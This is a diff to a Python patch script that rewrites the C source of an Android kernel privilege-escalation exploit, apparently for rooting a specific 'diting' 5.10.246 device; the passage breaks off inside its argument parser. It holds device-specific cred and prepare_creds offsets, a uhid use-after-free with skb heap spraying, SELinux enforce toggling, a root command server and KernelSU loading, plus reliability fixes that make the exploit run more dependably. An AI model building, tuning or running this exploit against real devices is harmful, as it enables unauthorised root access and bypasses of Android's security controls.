@@ -16,7 +16,6 @@ DST = os.path.join(HERE, "src")
 FILES = [
     ("src/exp.c", "exp.c"),
     ("src/poc.c", "poc.c"),
-    ("src/vuln_precheck.h", "vuln_precheck.h"),
     ("src/ksu_boot.c", "ksu_boot.c"),
     ("src/ksu_boot.h", "ksu_boot.h"),
     ("src/ko_patch.c", "ko_patch.c"),
@@ -41,6 +40,10 @@ REPL = [
     ("#define DEV_MAX_VALS     1524", "#define DEV_MAX_VALS     1508"),
     ("#define DEV_VALS         1528", "#define DEV_VALS         1512"),
     # --- cred trace selectors (diting) ---
+    (" *    (bytes_req 0xb0, prepare_creds call-site low21 0x18a128) and the",
+     " *    (bytes_req 0xa8, prepare_creds call-site low21 0x18585c) and the"),
+    (" * Offsets are for the 5.15.178 device build (vmlinux .symtab +",
+     " * Offsets are for the diting 5.10.246 device build (vmlinux .symtab +"),
     ("#define CRED_REQ 0xb0ULL        /* sizeof(struct cred) */",
      "#define CRED_REQ 0xa8ULL        /* sizeof(struct cred) */"),
     ("#define CRED_SITE_LOW21 0x18a128UL /* prepare_creds -> cred_jar alloc */",
@@ -82,21 +85,34 @@ static void rs_log(const char *fmt, ...) {
     va_start(ap, fmt);
     n = vsnprintf(b, sizeof(b), fmt, ap);
     va_end(ap);
-    if (n > 0)
-        (void)!write(rs_log_fd, b, (size_t)n);
+    if (n > 0) {
+        size_t len = (size_t)n;
+
+        if (len >= sizeof(b))
+            len = sizeof(b) - 1;
+        (void)!write(rs_log_fd, b, len);
+    }
 }
 
 /* run.sh pre-creates the command/proof files world-writable.  Opening an
  * existing file does not need directory write, which this process lacks
  * (fsuid/fsgid 0 fall into the "other" class of a 0771 directory).  Keep the
- * O_CREAT fallback for the standalone `exp rootserver` test. */
+ * O_CREAT fallback for the standalone `exp rootserver` test.  O_NOFOLLOW
+ * rejects a symlink planted in the shared /data/local/tmp directory. */
 static int rs_open_write(const char *path) {
-    int f = open(path, O_WRONLY | O_TRUNC);
+    int f = open(path, O_WRONLY | O_TRUNC | O_NOFOLLOW | O_CLOEXEC);
+    struct stat st;
 
+    if (f < 0 && errno != ELOOP)
+        f = open(path, O_CREAT | O_WRONLY | O_TRUNC | O_NOFOLLOW | O_CLOEXEC,
+                 0666);
     if (f < 0)
-        f = open(path, O_CREAT | O_WRONLY | O_TRUNC, 0666);
-    if (f >= 0)
-        (void)fchmod(f, 0666);
+        return f;
+    if (fstat(f, &st) != 0 || !S_ISREG(st.st_mode)) {
+        close(f);
+        return -1;
+    }
+    (void)fchmod(f, 0666);
     return f;
 }
 
@@ -104,7 +120,7 @@ static void rs_clear_cmd(int fd) {
     if (fd >= 0 && ftruncate(fd, 0) == 0)
         return;
     {
-        int f = open(RS_CMD, O_WRONLY | O_TRUNC);
+        int f = open(RS_CMD, O_WRONLY | O_TRUNC | O_NOFOLLOW | O_CLOEXEC);
 
         if (f >= 0)
             close(f);
@@ -365,6 +381,19 @@ static void rs_exec(char *line) {
                     close(sf);
                 }
             }
+        } else {
+            int ef = errno;
+            int sf;
+
+            rs_log("exec fork failed errno=%d\n", ef);
+            sf = rs_open_write(RS_STATUS);
+            if (sf >= 0) {
+                char b[64];
+                int n = snprintf(b, sizeof b, "rc=%d errno=%d\n", -1, ef);
+
+                (void)!write(sf, b, (size_t)n);
+                close(sf);
+            }
         }
     }
 }
@@ -378,9 +407,10 @@ static int rootserver_main(void) {
     setvbuf(stdout, NULL, _IONBF, 0);
     /* run.sh pre-creates this 0666; the O_CREAT fallback is only for the
      * standalone `exp rootserver` test. */
-    rs_log_fd = open(RS_LOG, O_WRONLY | O_APPEND);
-    if (rs_log_fd < 0)
-        rs_log_fd = open(RS_LOG, O_CREAT | O_WRONLY | O_APPEND, 0666);
+    rs_log_fd = open(RS_LOG, O_WRONLY | O_APPEND | O_NOFOLLOW | O_CLOEXEC);
+    if (rs_log_fd < 0 && errno != ELOOP)
+        rs_log_fd = open(RS_LOG, O_CREAT | O_WRONLY | O_APPEND | O_NOFOLLOW |
+                         O_CLOEXEC, 0666);
     if (rs_log_fd >= 0)
         (void)fchmod(rs_log_fd, 0666);
     rs_log("server start pid=%d uid=%u euid=%u logfd=%d errno=%d\n",
@@ -420,10 +450,10 @@ static int rootserver_main(void) {
     rs_proof("ROOTSERVER");
     end = time(NULL) + 300;
     while (time(NULL) < end) {
-        int cf = open(RS_CMD, O_RDWR);
+        int cf = open(RS_CMD, O_RDWR | O_NOFOLLOW | O_CLOEXEC);
 
         if (cf < 0 && errno == EACCES)
-            cf = open(RS_CMD, O_RDONLY);
+            cf = open(RS_CMD, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
         if (cf >= 0) {
             char line[512];
             ssize_t n = read(cf, line, sizeof(line) - 1);
@@ -487,15 +517,31 @@ LEAK_CMD = r'''
         unsigned llo = 0, lhi = 0;
         int lok = 0;
 
-        for (int i = 2; i < argc; i++)
-            if (!strcmp(argv[i], "--cpu") && i + 1 < argc)
-                lcpu = atoi(argv[++i]);
+        for (int i = 2; i < argc; i++) {
+            if (!strcmp(argv[i], "--cpu")) {
+                long lv;
+
+                if (i + 1 >= argc ||
+                    parse_long_range(argv[++i], 0, CPU_SETSIZE - 1,
+                                     &lv) != 0) {
+                    fprintf(stderr, "[-] invalid --cpu value\n");
+                    return 2;
+                }
+                lcpu = (int)lv;
+            } else {
+                fprintf(stderr, "[-] unknown leak option: %s\n", argv[i]);
+                return 2;
+            }
+        }
         {
             cpu_set_t set;
 
             CPU_ZERO(&set);
             CPU_SET(lcpu, &set);
-            (void)sched_setaffinity(0, sizeof(set), &set);
+            if (sched_setaffinity(0, sizeof(set), &set) != 0) {
+                perror("sched_setaffinity");
+                return 1;
+            }
         }
         for (int a = 0; a < 4 && !lok; a++) {
             if (a)
@@ -546,18 +592,22 @@ static int trace_avc_ptrs(const unsigned char *b, size_t n, int pid,
             size_t total;
             int data = 0;
             if (tl == 29) {
-                if (!td)
+                if (!td || o + 8 > end)
                     break;
-                total = 4 + trace_u32(b, o + 4);
+                total = 4 + (size_t)trace_u32(b, o + 4);
             } else if (tl == 30 || tl == 31) {
                 total = 8;
             } else if (tl == 0) {
-                total = 4 + trace_u32(b, o + 4);
+                if (o + 8 > end)
+                    break;
+                total = 4 + (size_t)trace_u32(b, o + 4);
                 data = 1;
             } else {
-                total = 4 + tl * 4;
+                total = 4 + (size_t)tl * 4;
                 data = 1;
             }
+            if (total < 4 || total > end - o)
+                break;
             size_t p = o + (tl == 0 ? 8 : 4);
             if (data && total >= 28 && p + 41 <= end) {
                 if ((int)trace_u32(b, p + 4) == pid) {
@@ -809,15 +859,40 @@ STEP6_NEW = r'''#ifndef DITING_NO_KSU
      *    is dead after the domain move, so it is a file. */
     {
         int kf = open("/data/local/tmp/ksu.cfg",
-                      O_CREAT | O_WRONLY | O_TRUNC, 0644);
+                      O_CREAT | O_WRONLY | O_TRUNC | O_NOFOLLOW | O_CLOEXEC,
+                      0644);
+        int cfg_bad = 0;
 
-        if (kf >= 0) {
-            char kb[320];
+        if (kf < 0) {
+            fprintf(stderr, "[-] ksu.cfg open failed errno=%d\n", errno);
+            cfg_bad = 1;
+        } else {
+            char kb[512];
             int kn = snprintf(kb, sizeof kb, "inline %#llx %s %s\n", slide,
                               syms, ksud_mode ? "late-load" : "finit_module");
 
-            (void)!write(kf, kb, (size_t)kn);
-            close(kf);
+            if (kn < 0 || (size_t)kn >= sizeof kb) {
+                fprintf(stderr, "[-] ksu.cfg entry too long (syms=%s)\n",
+                        syms);
+                cfg_bad = 1;
+            } else if (write(kf, kb, (size_t)kn) != kn) {
+                fprintf(stderr, "[-] ksu.cfg write failed errno=%d\n",
+                        errno);
+                cfg_bad = 1;
+            }
+            if (close(kf) != 0) {
+                fprintf(stderr, "[-] ksu.cfg close failed errno=%d\n",
+                        errno);
+                cfg_bad = 1;
+            }
+        }
+        if (cfg_bad) {
+            if (go >= 0) {
+                char q = 'Q';
+
+                (void)!write(go, &q, 1);
+            }
+            _exit(1);
         }
     }
 #else
@@ -854,6 +929,7 @@ STEP9_NEW = r'''    /* 9. Wait (bounded) for the child's final shell proof to la
      *    build runs finit_module + ksud install inside the child before it
      *    opens cve99491.sh.out, so give it a larger window. */
     {
+        int saw_final = 0;
 #ifdef DITING_NO_KSU
         long dl = now_ms() + 30000;
 #else
@@ -861,23 +937,38 @@ STEP9_NEW = r'''    /* 9. Wait (bounded) for the child's final shell proof to la
 #endif
 
         while (now_ms() < dl) {
-            int sf = open("/data/local/tmp/cve99491.sh.out", O_RDONLY);
+            int sf = open("/data/local/tmp/cve99491.sh.out",
+                          O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
 
             if (sf >= 0) {
                 char sb[64];
                 ssize_t sn = read(sf, sb, sizeof(sb));
 
                 close(sf);
-                if (sn > 0)
+                if (sn > 0) {
+                    saw_final = 1;
                     break;
+                }
             }
             usleep(100000);
         }
+        if (saw_final) {
 #ifdef DITING_NO_KSU
-        printf("[*] child final stage finished (ksu disabled)\n");
+            printf("[*] child final stage finished (ksu disabled)\n");
 #else
-        printf("[*] child final stage finished (ksu enabled)\n");
+            printf("[*] child final stage finished (ksu enabled)\n");
 #endif
+        } else {
+            fprintf(stderr, "[-] child final stage did not start in time\n");
+        }
+        final_stage_ok = saw_final;
+        if (!saw_final) {
+            if (go >= 0) {
+                char q = 'Q';
+
+                (void)!write(go, &q, 1);
+            }
+        }
     }
 '''
 
@@ -1350,15 +1441,49 @@ static int direct_uaf_write_ex("""
     text = text.replace(STEP6_OLD, STEP6_NEW)
 
     # ksu_child_stage: read ksud_mode from ksu.cfg and setenv
-    _kcs_old = """    if (sscanf(cb, "%15s %llx %159s", mode, &slide, syms) < 2)
-        return;"""
-    _kcs_new = """    char ksm[16] = "";
-    if (sscanf(cb, "%15s %llx %159s %15s", mode, &slide, syms, ksm) < 2)
+    _kcs_old = """    char cb[256], mode[16] = "", syms[160] = "";
+    unsigned long long slide = 0;
+    int cf = open("/data/local/tmp/ksu.cfg", O_RDONLY);
+    int n, rc;
+
+    if (cf < 0)
         return;
-    if (ksm[0])
-        setenv("KSUD_MODE", ksm, 1);
-    else
-        setenv("KSUD_MODE", "finit_module", 1);"""
+    n = (int)read(cf, cb, sizeof(cb) - 1);
+    close(cf);
+    unlink("/data/local/tmp/ksu.cfg");
+    if (n <= 0)
+        return;
+    cb[n] = 0;
+    if (sscanf(cb, "%15s %llx %159s", mode, &slide, syms) < 2)
+        return;"""
+    _kcs_new = """    char cb[1024], mode[16] = "", syms[512] = "", ksm[16] = "";
+    unsigned long long slide = 0;
+    int cf = open("/data/local/tmp/ksu.cfg", O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
+    int n, rc, consumed = 0;
+
+    if (cf < 0)
+        return;
+    n = (int)read(cf, cb, sizeof(cb) - 1);
+    close(cf);
+    unlink("/data/local/tmp/ksu.cfg");
+    if (n <= 0)
+        return;
+    cb[n] = 0;
+    if (sscanf(cb, "%15s %llx %511s %15s %n", mode, &slide, syms, ksm,
+               &consumed) < 2)
+        return;
+    if (consumed > 0) {
+        while (cb[consumed] == ' ' || cb[consumed] == '\\t' ||
+               cb[consumed] == '\\n' || cb[consumed] == '\\r')
+            consumed++;
+        if (cb[consumed] != 0)
+            return;
+    }
+    if (!ksm[0])
+        snprintf(ksm, sizeof ksm, "finit_module");
+    if (strcmp(ksm, "late-load") != 0 && strcmp(ksm, "finit_module") != 0)
+        return;
+    setenv("KSUD_MODE", ksm, 1);"""
     if text.count(_kcs_old) == 1:
         text = text.replace(_kcs_old, _kcs_new)
     else:
@@ -1737,6 +1862,1027 @@ static int direct_uaf_write_ex("""
     if text.count(_sw_old) == 1:
         text = text.replace(_sw_old, _sw_new)
 
+    # ---- source-audit hardening: bounds, errors, validation -------------
+
+    # Trace record parser: never read past `end` (both cred and AVC scanners;
+    # the AVC scanner was already replaced above with the fixed AVC_FN).
+    _trace_old = (
+        "        while (o + 4 <= end) {\n"
+        "            unsigned hdr = trace_u32(b, o), tl = hdr & 31, td = hdr >> 5;\n"
+        "            size_t total;\n"
+        "            int data = 0;\n"
+        "            if (tl == 29) {\n"
+        "                if (!td)\n"
+        "                    break;\n"
+        "                total = 4 + trace_u32(b, o + 4);\n"
+        "            } else if (tl == 30 || tl == 31) {\n"
+        "                total = 8;\n"
+        "            } else if (tl == 0) {\n"
+        "                total = 4 + trace_u32(b, o + 4);\n"
+        "                data = 1;\n"
+        "            } else {\n"
+        "                total = 4 + tl * 4;\n"
+        "                data = 1;\n"
+        "            }\n"
+        "            size_t p = o + (tl == 0 ? 8 : 4);\n"
+        "            if (data && total >= 28 && p + 41 <= end &&\n"
+        "                (int)trace_u32(b, p + 4) == pid) {"
+    )
+    _trace_new = (
+        "        while (o + 4 <= end) {\n"
+        "            unsigned hdr = trace_u32(b, o), tl = hdr & 31, td = hdr >> 5;\n"
+        "            size_t total;\n"
+        "            int data = 0;\n"
+        "            if (tl == 29) {\n"
+        "                if (!td || o + 8 > end)\n"
+        "                    break;\n"
+        "                total = 4 + (size_t)trace_u32(b, o + 4);\n"
+        "            } else if (tl == 30 || tl == 31) {\n"
+        "                total = 8;\n"
+        "            } else if (tl == 0) {\n"
+        "                if (o + 8 > end)\n"
+        "                    break;\n"
+        "                total = 4 + (size_t)trace_u32(b, o + 4);\n"
+        "                data = 1;\n"
+        "            } else {\n"
+        "                total = 4 + (size_t)tl * 4;\n"
+        "                data = 1;\n"
+        "            }\n"
+        "            if (total < 4 || total > end - o)\n"
+        "                break;\n"
+        "            size_t p = o + (tl == 0 ? 8 : 4);\n"
+        "            if (data && total >= 28 && p + 41 <= end &&\n"
+        "                (int)trace_u32(b, p + 4) == pid) {"
+    )
+    if text.count(_trace_old) != 1:
+        die("trace_cred_ptr parser block not found")
+    text = text.replace(_trace_old, _trace_new)
+
+    # spray_fire: distribute over the CPUs actually in the affinity mask and
+    # write exactly n skbs (previously n/8 per CPU regardless of mask).
+    _sf_old = (
+        "static int spray_fire(long n, const unsigned char *buf) {\n"
+        "    cpu_set_t saved, one;\n"
+        "    if (sched_getaffinity(0, sizeof(saved), &saved) < 0)\n"
+        "        return -1;\n"
+        "    long per_cpu = n / 8;\n"
+        "    for (int c = 0; c < 8; c++) {\n"
+        "        if (!CPU_ISSET(c, &saved))\n"
+        "            continue;\n"
+        "        CPU_ZERO(&one);\n"
+        "        CPU_SET(c, &one);\n"
+        "        sched_setaffinity(0, sizeof(one), &one);\n"
+        "        for (long i = 0; i < per_cpu; i++) {\n"
+        "            int p = (int)(i % SPRAY_PAIRS);\n"
+        "            if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN) {\n"
+        "                perror(\"spray write\");\n"
+        "                sched_setaffinity(0, sizeof(saved), &saved);\n"
+        "                return -1;\n"
+        "            }\n"
+        "        }\n"
+        "    }\n"
+        "    sched_setaffinity(0, sizeof(saved), &saved);\n"
+        "    return 0;\n"
+        "}\n"
+    )
+    _sf_new = (
+        "static int spray_fire(long n, const unsigned char *buf) {\n"
+        "    cpu_set_t saved, one;\n"
+        "    int avail = 0, idx = 0;\n"
+        "    long per_cpu, extra;\n"
+        "\n"
+        "    if (sched_getaffinity(0, sizeof(saved), &saved) < 0)\n"
+        "        return -1;\n"
+        "    for (int c = 0; c < 8; c++)\n"
+        "        if (CPU_ISSET(c, &saved))\n"
+        "            avail++;\n"
+        "    if (avail <= 0)\n"
+        "        return -1;\n"
+        "    per_cpu = n / avail;\n"
+        "    extra = n % avail;\n"
+        "    for (int c = 0; c < 8; c++) {\n"
+        "        long count;\n"
+        "\n"
+        "        if (!CPU_ISSET(c, &saved))\n"
+        "            continue;\n"
+        "        count = per_cpu + (idx++ < extra ? 1 : 0);\n"
+        "        CPU_ZERO(&one);\n"
+        "        CPU_SET(c, &one);\n"
+        "        if (sched_setaffinity(0, sizeof(one), &one) != 0) {\n"
+        "            perror(\"sched_setaffinity\");\n"
+        "            sched_setaffinity(0, sizeof(saved), &saved);\n"
+        "            return -1;\n"
+        "        }\n"
+        "        for (long i = 0; i < count; i++) {\n"
+        "            int p = (int)(i % SPRAY_PAIRS);\n"
+        "            if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN) {\n"
+        "                perror(\"spray write\");\n"
+        "                sched_setaffinity(0, sizeof(saved), &saved);\n"
+        "                return -1;\n"
+        "            }\n"
+        "        }\n"
+        "    }\n"
+        "    sched_setaffinity(0, sizeof(saved), &saved);\n"
+        "    return 0;\n"
+        "}\n"
+    )
+    if text.count(_sf_old) != 1:
+        die("spray_fire block not found")
+    text = text.replace(_sf_old, _sf_new)
+
+    # wait_child_main: exit on pipe EOF/error (no busy spin), and do not run
+    # the final stage when go.flag timed out.
+    _wc_read_old = (
+        "    for (;;) {\n"
+        "        char c;\n"
+        "        ssize_t n = read(3, &c, 1);\n"
+        "        uint32_t ids[2];\n"
+        "        if (n <= 0) {\n"
+        "            usleep(10000);\n"
+        "            continue;\n"
+        "        }\n"
+    )
+    _wc_read_new = (
+        "    for (;;) {\n"
+        "        char c;\n"
+        "        ssize_t n;\n"
+        "        uint32_t ids[2];\n"
+        "\n"
+        "        do {\n"
+        "            n = read(3, &c, 1);\n"
+        "        } while (n < 0 && errno == EINTR);\n"
+        "        if (n == 0)\n"
+        "            _exit(2);  /* parent closed the command pipe */\n"
+        "        if (n < 0) {\n"
+        "            if (errno == EAGAIN || errno == EWOULDBLOCK) {\n"
+        "                usleep(10000);\n"
+        "                continue;\n"
+        "            }\n"
+        "            _exit(2);\n"
+        "        }\n"
+    )
+    if text.count(_wc_read_old) != 1:
+        die("wait_child_main read block not found")
+    text = text.replace(_wc_read_old, _wc_read_new)
+
+    _wc_flag_old = (
+        "            for (int i = 0; i < 1200; i++) {\n"
+        "                int gf = open(\"/data/local/tmp/go.flag\", O_RDONLY);\n"
+        "                if (gf >= 0) {\n"
+        "                    char gb;\n"
+        "                    (void)!read(gf, &gb, 1);\n"
+        "                    close(gf);\n"
+        "                    break;\n"
+        "                }\n"
+        "                usleep(100000);\n"
+        "            }\n"
+        "            child_final_stage();\n"
+        "            _exit(3);"
+    )
+    _wc_flag_new = (
+        "            int got_flag = 0;\n"
+        "            for (int i = 0; i < 1200; i++) {\n"
+        "                int gf = open(\"/data/local/tmp/go.flag\",\n"
+        "                              O_RDONLY | O_NOFOLLOW | O_CLOEXEC);\n"
+        "                if (gf >= 0) {\n"
+        "                    char gb;\n"
+        "                    if (read(gf, &gb, 1) == 1)\n"
+        "                        got_flag = 1;\n"
+        "                    close(gf);\n"
+        "                    if (got_flag)\n"
+        "                        break;\n"
+        "                }\n"
+        "                usleep(100000);\n"
+        "            }\n"
+        "            if (!got_flag) {\n"
+        "                fprintf(stderr, \"[-] child: go.flag timeout\\n\");\n"
+        "                _exit(4);\n"
+        "            }\n"
+        "            child_final_stage();\n"
+        "            _exit(3);"
+    )
+    if text.count(_wc_flag_old) != 1:
+        die("wait_child_main go.flag block not found")
+    text = text.replace(_wc_flag_old, _wc_flag_new)
+
+    # read_full: retry EINTR instead of treating it as EOF.
+    _rf_old = (
+        "    while (got < n) {\n"
+        "        ssize_t r = read(fd, p + got, n - got);\n"
+        "        if (r <= 0)\n"
+        "            return -1;\n"
+        "        got += (size_t)r;\n"
+        "    }"
+    )
+    _rf_new = (
+        "    while (got < n) {\n"
+        "        ssize_t r = read(fd, p + got, n - got);\n"
+        "        if (r < 0 && errno == EINTR)\n"
+        "            continue;\n"
+        "        if (r <= 0)\n"
+        "            return -1;\n"
+        "        got += (size_t)r;\n"
+        "    }"
+    )
+    if text.count(_rf_old) != 1:
+        die("read_full loop not found")
+    text = text.replace(_rf_old, _rf_new)
+
+    # spawn_wait_child: close the first pipe when the second pipe fails.
+    _sp_old = (
+        "    int go[2], st[2];\n"
+        "    if (pipe(go) || pipe(st))\n"
+        "        return -1;\n"
+    )
+    _sp_new = (
+        "    int go[2], st[2];\n"
+        "    if (pipe(go) != 0)\n"
+        "        return -1;\n"
+        "    if (pipe(st) != 0) {\n"
+        "        close(go[0]);\n"
+        "        close(go[1]);\n"
+        "        return -1;\n"
+        "    }\n"
+    )
+    if text.count(_sp_old) != 1:
+        die("spawn_wait_child pipe block not found")
+    text = text.replace(_sp_old, _sp_new)
+
+    # direct_uaf_write_ex: propagate spray/report failures instead of
+    # silently reporting success.
+    _du_old = (
+        "    uhid_destroy(fd_t);\n"
+        "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
+        "    spray_drain();\n"
+        "    spray_spread(spray_n, spread_ms, spray_buf);\n"
+        "    {\n"
+        "        unsigned char rep[2] = { 0x02, 0x02 }; /* MUTE_DEVICE=1 */\n"
+        "\n"
+        "        uhid_input_raw(fd_p, rep, sizeof(rep));\n"
+        "    }\n"
+        "    usleep(150000);\n"
+        "    rc = 0;"
+    )
+    _du_new = (
+        "    uhid_destroy(fd_t);\n"
+        "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
+        "    spray_drain();\n"
+        "    if (spray_spread(spray_n, spread_ms, spray_buf) < 0)\n"
+        "        goto out;\n"
+        "    {\n"
+        "        unsigned char rep[2] = { 0x02, 0x02 }; /* MUTE_DEVICE=1 */\n"
+        "\n"
+        "        if (uhid_input_raw(fd_p, rep, sizeof(rep)) < 0)\n"
+        "            goto out;\n"
+        "    }\n"
+        "    usleep(150000);\n"
+        "    rc = 0;"
+    )
+    if text.count(_du_old) != 1:
+        die("direct_uaf_write_ex block not found")
+    text = text.replace(_du_old, _du_new)
+
+    # child_final_stage: report Enforcing restore failures instead of
+    # ignoring the write result.
+    _ce_old = (
+        "    {\n"
+        "        int ef = open(\"/sys/fs/selinux/enforce\", O_WRONLY);\n"
+        "\n"
+        "        if (ef >= 0) {\n"
+        "            (void)!write(ef, \"1\", 1);\n"
+        "            close(ef);\n"
+        "        }\n"
+        "    }\n"
+        "    /* Serve root commands from this very process: do not exec."
+    )
+    _ce_new = (
+        "    {\n"
+        "        int ef = open(\"/sys/fs/selinux/enforce\", O_WRONLY);\n"
+        "\n"
+        "        if (ef < 0) {\n"
+        "            printf(\"[-] restore enforce open errno=%d\\n\", errno);\n"
+        "        } else {\n"
+        "            if (write(ef, \"1\", 1) != 1)\n"
+        "                printf(\"[-] restore enforce write errno=%d\\n\", errno);\n"
+        "            close(ef);\n"
+        "        }\n"
+        "        if (selinux_enforce_now() != 1)\n"
+        "            printf(\"[-] enforce still not 1 after restore\\n\");\n"
+        "    }\n"
+        "    /* Serve root commands from this very process: do not exec."
+    )
+    if text.count(_ce_old) != 1:
+        die("child_final_stage enforce block not found")
+    text = text.replace(_ce_old, _ce_new)
+
+    # Pre-create proof files with O_TRUNC|O_NOFOLLOW and check failures.
+    _pl_old = (
+        "            int lf = open(logs[i], O_CREAT | O_WRONLY, 0666);\n"
+        "\n"
+        "            if (lf >= 0) {\n"
+        "                fchmod(lf, 0666);\n"
+        "                close(lf);\n"
+        "            }"
+    )
+    _pl_new = (
+        "            int lf = open(logs[i], O_CREAT | O_WRONLY | O_TRUNC |\n"
+        "                          O_NOFOLLOW | O_CLOEXEC, 0666);\n"
+        "\n"
+        "            if (lf < 0) {\n"
+        "                fprintf(stderr, \"[-] cannot create %s errno=%d\\n\",\n"
+        "                        logs[i], errno);\n"
+        "                return 1;\n"
+        "            }\n"
+        "            if (fchmod(lf, 0666) != 0)\n"
+        "                fprintf(stderr, \"[-] chmod %s failed errno=%d\\n\",\n"
+        "                        logs[i], errno);\n"
+        "            if (close(lf) != 0) {\n"
+        "                fprintf(stderr, \"[-] close %s failed errno=%d\\n\",\n"
+        "                        logs[i], errno);\n"
+        "                return 1;\n"
+        "            }"
+    )
+    if text.count(_pl_old) != 1:
+        die("proof log pre-create block not found")
+    text = text.replace(_pl_old, _pl_new)
+
+    # Declare final-stage result before step 6.
+    _fs_decl_old = "    int avc_ok = 0;\n"
+    _fs_decl_new = "    int final_stage_ok = 0;\n\n    int avc_ok = 0;\n"
+    if text.count(_fs_decl_old) != 1:
+        die("avc_ok declaration not found")
+    text = text.replace(_fs_decl_old, _fs_decl_new)
+    # Move final_stage_ok declaration to main scope (before step 6 block):
+    # the AVC_PARENT marker is at main scope, so this is already a local of
+    # main; it is simply declared before step 6/7 and used in step 9.
+
+    # go.flag creation: O_NOFOLLOW + check open/write so a failure fails
+    # fast instead of waiting for the child's 120 s timeout.
+    _gf_old = (
+        "        int gg = open(\"/data/local/tmp/go.flag\",\n"
+        "                      O_CREAT | O_WRONLY | O_TRUNC, 0644);\n"
+        "\n"
+        "        if (gg >= 0) {\n"
+        "            (void)!write(gg, \"1\", 1);\n"
+        "            close(gg);\n"
+        "        }\n"
+    )
+    _gf_new = (
+        "        int gg = open(\"/data/local/tmp/go.flag\",\n"
+        "                      O_CREAT | O_WRONLY | O_TRUNC | O_NOFOLLOW |\n"
+        "                      O_CLOEXEC, 0644);\n"
+        "\n"
+        "        if (gg < 0 || write(gg, \"1\", 1) != 1 || close(gg) != 0) {\n"
+        "            fprintf(stderr, \"[-] cannot create go.flag errno=%d\\n\",\n"
+        "                    errno);\n"
+        "            if (gg >= 0)\n"
+        "                close(gg);\n"
+        "            kill(child, SIGKILL);\n"
+        "            return 1;\n"
+        "        }\n"
+    )
+    if text.count(_gf_old) != 1:
+        die("go.flag block not found")
+    text = text.replace(_gf_old, _gf_new)
+
+    # Final return reflects whether the child final stage actually started.
+    _ret_old = (
+        "    spray_release();\n"
+        "    printf(\"[+] done\\n\");\n"
+        "    return 0;\n"
+        "}\n"
+    )
+    _ret_new = (
+        "    spray_release();\n"
+        "    if (final_stage_ok)\n"
+        "        printf(\"[+] done\\n\");\n"
+        "    else\n"
+        "        printf(\"[-] done with failure\\n\");\n"
+        "    return final_stage_ok ? 0 : 1;\n"
+        "}\n"
+    )
+    if text.count(_ret_old) != 1:
+        die("main final return block not found")
+    text = text.replace(_ret_old, _ret_new)
+
+    # Strict CLI argument validation + updated usage.
+    _usage_old = (
+        "        \"usage: %s [--spray N] [--spread N MS] [--cpu N] [--syms PATH]\\n\"\n"
+    )
+    _usage_new = (
+        "        \"usage: %s [--spray N] [--spread N MS] [--cpu SPEC] [--syms PATH]\\n\"\n"
+        "        \"          [--patch-delay MS] [--avc-mode newest|allcand|percan|classic]\\n\"\n"
+        "        \"          [--avc-schedule MODE:ROUNDS[:DELAY],...] [--attempts N]\\n\"\n"
+        "        \"          [--ksud-mode finit_module|late-load]\\n\"\n"
+    )
+    if text.count(_usage_old) != 1:
+        die("usage line not found")
+    text = text.replace(_usage_old, _usage_new)
+
+    _helpers = r'''static int parse_long_range(const char *s, long min, long max,
+                            long *out) {
+    char *end = NULL;
+    long v;
+
+    if (!s || !*s)
+        return -1;
+    errno = 0;
+    v = strtol(s, &end, 10);
+    if (errno != 0 || end == s || *end != 0 || v < min || v > max)
+        return -1;
+    *out = v;
+    return 0;
+}
+
+static int parse_avc_mode_name(const char *m) {
+    if (!strcmp(m, "newest"))
+        return 0;
+    if (!strcmp(m, "allcand"))
+        return 1;
+    if (!strcmp(m, "percan"))
+        return 2;
+    if (!strcmp(m, "classic"))
+        return 3;
+    return -1;
+}
+
+static int parse_cpu_spec(const char *spec, int *mask_out) {
+    char cbuf[64];
+    int mask = 0;
+    size_t sl = strlen(spec);
+    char *save = NULL;
+    char *tok;
+
+    if (sl == 0 || sl >= sizeof(cbuf))
+        return -1;
+    memcpy(cbuf, spec, sl + 1);
+    for (tok = strtok_r(cbuf, ",", &save); tok;
+         tok = strtok_r(NULL, ",", &save)) {
+        char *dash = strchr(tok, '-');
+
+        if (dash) {
+            char abuf[16];
+            long a, b;
+            size_t alen;
+
+            if (dash == tok || dash[1] == 0 || strchr(dash + 1, '-'))
+                return -1;
+            alen = (size_t)(dash - tok);
+            if (alen >= sizeof(abuf))
+                return -1;
+            memcpy(abuf, tok, alen);
+            abuf[alen] = 0;
+            if (parse_long_range(abuf, 0, 7, &a) != 0 ||
+                parse_long_range(dash + 1, 0, 7, &b) != 0 || a > b)
+                return -1;
+            for (long c = a; c <= b; c++)
+                mask |= 1 << c;
+        } else {
+            long c;
+
+            if (parse_long_range(tok, 0, 7, &c) != 0)
+                return -1;
+            mask |= 1 << c;
+        }
+    }
+    if (mask == 0)
+        return -1;
+    *mask_out = mask;
+    return 0;
+}
+
+'''
+    _main_anchor = "int main(int argc, char **argv) {\n"
+    if text.count(_main_anchor) != 1:
+        die("main anchor not found")
+    text = text.replace(_main_anchor, _helpers + _main_anchor)
+
+    _cli_start = (
+        "    for (int i = 1; i < argc; i++) {\n"
+        "        if (!strcmp(argv[i], \"--spray\") && i + 1 < argc)\n"
+    )
+    _cli_end = "    printf(\"[*] spray=%ld spread=%ldms\\n\", spray_n, spread_ms);"
+    cs = text.find(_cli_start)
+    ce = text.find(_cli_end)
+    if cs < 0 or ce < 0 or ce <= cs:
+        die("CLI option parser block not found")
+    _cli_new = r'''    for (int i = 1; i < argc; i++) {
+        if (!strcmp(argv[i], "--spray")) {
+            if (i + 1 >= argc ||
+                parse_long_range(argv[++i], 1, 65536, &spray_n) != 0) {
+                fprintf(stderr, "[-] invalid --spray value (1..65536)\n");
+                return 2;
+            }
+        } else if (!strcmp(argv[i], "--spread")) {
+            long s_n, s_ms;
+
+            if (i + 2 >= argc ||
+                parse_long_range(argv[i + 1], 1, 65536, &s_n) != 0 ||
+                parse_long_range(argv[i + 2], 1, 60000, &s_ms) != 0) {
+                fprintf(stderr, "[-] invalid --spread values\n");
+                return 2;
+            }
+            spray_n = s_n;
+            spread_ms = s_ms;
+            i += 2;
+        } else if (!strcmp(argv[i], "--cpu")) {
+            if (i + 1 >= argc || parse_cpu_spec(argv[++i], &cpu) != 0) {
